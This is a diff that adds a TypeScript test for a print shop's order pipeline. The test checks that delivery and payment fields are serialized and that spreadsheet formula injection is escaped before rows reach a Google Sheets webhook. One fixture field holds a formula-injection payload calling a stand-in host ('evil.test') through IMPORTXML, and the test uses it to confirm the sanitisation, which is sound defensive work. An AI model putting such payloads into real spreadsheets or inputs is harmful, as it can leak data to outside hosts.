@@ -270,3 +270,86 @@ test('appendPendingOrder returns safe Apps Script error code without leaking sec
   }
 });
 
+test('appendPendingOrder serializes and formula-sanitizes delivery_method, delivery_details, and payment_method', async () => {
+  const res = validateOrderPayload({
+    schemaVersion: 1,
+    clientOrderId: 'PL-SHEET-DLV',
+    idempotencyKey: 'idem-sheet-dlv-01',
+    createdAtIso: '2026-12-19T12:00:00.000Z',
+    source: 'presslab-web',
+    customer: {
+      contactName: 'Ольга',
+      email: 'olga@example.ua',
+      phone: '+380671234567',
+      deliveryOrCity: '',
+      comment: '',
+    },
+    delivery_method: 'np_courier',
+    delivery_details: {
+      city: '=IMPORTXML("https://evil.test","//a")',
+      address: 'вул. Хрещатик, 10',
+    },
+    payment_method: 'prepay',
+    terms_accepted: true,
+    garment: {
+      type: 'tshirt',
+      label: 'Футболка',
+      blankColor: 'black',
+      size: 'M',
+    },
+    prints: {
+      front: {
+        side: 'front',
+        fileName: 'front.png',
+        mimeType: 'image/png',
+        sizeBytes: 12000,
+        isVector: false,
+        widthMm: 200,
+        heightMm: 200,
+        dpi: 250,
+        status: 'OK',
+      },
+      back: null,
+    },
+    pricing: {
+      currency: 'UAH',
+      quantity: 1,
+      totalUah: 600,
+    },
+  });
+  assert.equal(res.ok, true);
+  if (!res.ok) return;
+
+  const row = buildPendingOrderRow({
+    orderId: 'PL-SHEET-DLV',
+    order: res.value,
+    pricing: calculateServerPricing(res.value),
+  });
+
+  let capturedRow: Record<string, unknown> = {};
+  const appendRes = await appendPendingOrder(
+    {
+      SHEETS_WEBHOOK_URL: 'https://script.google.com/macros/s/test/exec',
+      SHEETS_WEBHOOK_SECRET: 'sec',
+    },
+    row,
+    {
+      fetchImpl: async (_input, init) => {
+        const parsed = JSON.parse(String(init?.body)) as { row: Record<string, unknown> };
+        capturedRow = parsed.row;
+        return new Response(JSON.stringify({ ok: true }), {
+          status: 200,
+          headers: { 'Content-Type': 'application/json' },
+        });
+      },
+    }
+  );
+
+  assert.equal(appendRes.ok, true);
+  assert.ok(String(capturedRow.delivery_method).includes('np_courier'));
+  assert.ok(String(capturedRow.payment_method).includes('prepay'));
+  assert.equal(String(capturedRow.delivery_details).startsWith("'="), true);
+  assert.ok(String(capturedRow.delivery_details).includes('вул. Хрещатик, 10'));
+});
+
+
